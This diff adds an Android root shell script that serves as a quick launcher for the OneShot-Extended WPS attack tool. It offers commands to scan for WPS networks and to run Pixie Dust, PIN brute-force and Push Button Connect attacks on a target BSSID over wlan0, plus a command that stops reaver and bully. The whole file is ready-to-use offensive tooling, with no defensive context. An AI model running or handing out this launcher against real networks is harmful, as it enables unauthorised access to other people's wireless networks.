@@ -1,0 +1,69 @@
+#!/system/bin/sh
+# OneShot-Extended Quick Launcher
+# Usage: ose [command] [options]
+
+ONESHOT_DIR="/data/adb/oneshot-extended"
+
+case "$1" in
+    scan)
+        echo "=== Scanning for WPS Networks ==="
+        cmd wifi start-scan
+        sleep 5
+        cmd wifi list-scan-results | grep -i wps
+        ;;
+    pixie)
+        if [ -z "$2" ]; then
+            echo "Usage: ose pixie <BSSID>"
+            echo "Example: ose pixie 00:11:22:33:44:55"
+            exit 1
+        fi
+        echo "=== Pixie Dust Attack on $2 ==="
+        $ONESHOT_DIR/run-root.sh -i wlan0 -b "$2" -K
+        ;;
+    brute)
+        if [ -z "$2" ]; then
+            echo "Usage: ose brute <BSSID> [PIN]"
+            exit 1
+        fi
+        echo "=== Bruteforce Attack on $2 ==="
+        if [ -n "$3" ]; then
+            $ONESHOT_DIR/run-root.sh -i wlan0 -b "$2" --bruteforce -p "$3"
+        else
+            $ONESHOT_DIR/run-root.sh -i wlan0 -b "$2" --bruteforce
+        fi
+        ;;
+    pbc)
+        if [ -z "$2" ]; then
+            echo "Usage: ose pbc <BSSID>"
+            exit 1
+        fi
+        echo "=== PBC Attack on $2 ==="
+        $ONESHOT_DIR/run-root.sh -i wlan0 -b "$2" --pbc
+        ;;
+    stop)
+        echo "=== Stopping Attacks ==="
+        pkill -f ose.py
+        pkill -f reaver
+        pkill -f bully
+        ;;
+    help|*)
+        echo "OneShot-Extended WPS - Quick Commands"
+        echo ""
+        echo "Usage: ose <command> [options]"
+        echo ""
+        echo "Commands:"
+        echo "  scan              Scan for WPS networks"
+        echo "  pixie <BSSID>     Pixie Dust attack"
+        echo "  brute <BSSID> [PIN]  Bruteforce attack"
+        echo "  pbc <BSSID>       Push Button Connect"
+        echo "  stop              Stop all attacks"
+        echo "  help              Show this help"
+        echo ""
+        echo "Examples:"
+        echo "  ose scan"
+        echo "  ose pixie 00:11:22:33:44:55"
+        echo "  ose brute 00:11:22:33:44:55 12345670"
+        echo "  ose pbc 00:11:22:33:44:55"
+        echo "  ose stop"
+        ;;
+esac
